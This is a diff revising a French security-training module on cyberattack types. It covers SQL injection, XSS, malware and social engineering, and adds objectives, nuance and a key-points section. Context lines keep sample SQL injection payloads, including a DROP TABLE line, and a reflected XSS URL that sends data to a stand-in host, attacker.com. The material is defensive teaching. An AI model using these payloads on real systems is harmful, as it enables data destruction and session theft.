@@ -1,8 +1,10 @@
 # Types de cyberattaques
 
+> Objectifs : reconnaître les injections, le XSS, les principaux types de logiciels malveillants et l'ingénierie sociale, et connaître les défenses correspondantes.
+
 Connaître les techniques d'attaque est essentiel pour savoir se défendre. Ce module couvre les attaques les plus répandues et les plus dangereuses.
 
-## Injections : le n° 1 de l'OWASP
+## Injections : un risque classique du Top 10 de l'OWASP
 
 Les attaques par injection se produisent lorsque des données non validées sont envoyées à un interpréteur (SQL, shell, LDAP). La plus connue est l'injection SQL.
 
@@ -22,9 +24,11 @@ username = ' OR '1'='1
 username = '; DROP TABLE users; --
 ```
 
-### Défense : les requêtes préparées
+Le payload destructeur ne fonctionne que si le pilote de base de données accepte plusieurs instructions dans un même appel. Beaucoup le refusent (le pilote SQLite de Python, par exemple), mais le premier payload n'en a pas besoin : ne comptez jamais là-dessus.
 
-La seule défense efficace consiste à ne jamais concaténer de données utilisateur dans une requête SQL.
+### Défense : les requêtes préparées
+
+La défense fiable consiste à ne jamais concaténer de données utilisateur dans une requête SQL.
 
 ```php
 // PHP PDO — requête préparée
@@ -43,7 +47,7 @@ $stmt->execute([$username]);
 
 ## XSS : Cross-Site Scripting
 
-Le XSS permet d'injecter du JavaScript malveillant dans une page web consultée par d'autres utilisateurs. C'est le principal vecteur de vol de session et d'hameçonnage.
+Le XSS permet d'injecter du JavaScript malveillant dans une page web consultée par d'autres utilisateurs. C'est un vecteur courant de vol de session et d'hameçonnage.
 
 ### XSS réfléchi
 
@@ -55,7 +59,7 @@ https://site.com/search?q=<script>document.location='http://attacker.com/steal?c
 
 ### XSS stocké (persistant)
 
-Le script est enregistré dans la base de données et s'exécute pour chaque visiteur. Le type le plus dangereux.
+Le script est enregistré dans la base de données et s'exécute pour chaque visiteur. Souvent le type le plus dangereux.
 
 ### Défenses contre le XSS
 
@@ -63,7 +67,7 @@ Le script est enregistré dans la base de données et s'exécute pour chaque vis
 // ✅ Sûr — textContent encode automatiquement
 element.textContent = userInput;
 
-// ❌ Dangereux — innerHTML exécute les scripts
+// ❌ Dangereux — innerHTML interprète le HTML (un <img onerror=...> exécute du code)
 element.innerHTML = userInput;
 ```
 
@@ -102,7 +106,7 @@ Un réseau de machines infectées contrôlées par un serveur C2 (Command and Co
 
 ## Ingénierie sociale
 
-La plupart des attaques réussies comportent une part d'ingénierie sociale. L'humain reste le maillon le plus faible.
+De nombreuses attaques réussies comportent une part d'ingénierie sociale. L'humain reste le maillon le plus faible.
 
 ### Hameçonnage (phishing)
 
@@ -177,6 +181,13 @@ Un script conservé sur le serveur et servi à tous est un XSS stocké (persista
 Où le script est-il conservé ?
 ```
 
+
+## Points clés : les attaques
+
+- Séparez données et code : les requêtes préparées arrêtent l'injection SQL.
+- Traitez les saisies comme du texte, jamais comme du HTML ; ajoutez une CSP et des cookies `HttpOnly` contre le XSS.
+- Un ver se propage seul et un rançongiciel chiffre les fichiers : correctifs et sauvegardes hors ligne limitent les deux.
+- Beaucoup d'attaques visent les personnes : vérifiez les identités et activez l'authentification multifacteur.
 
 ## Quiz : les attaques
 
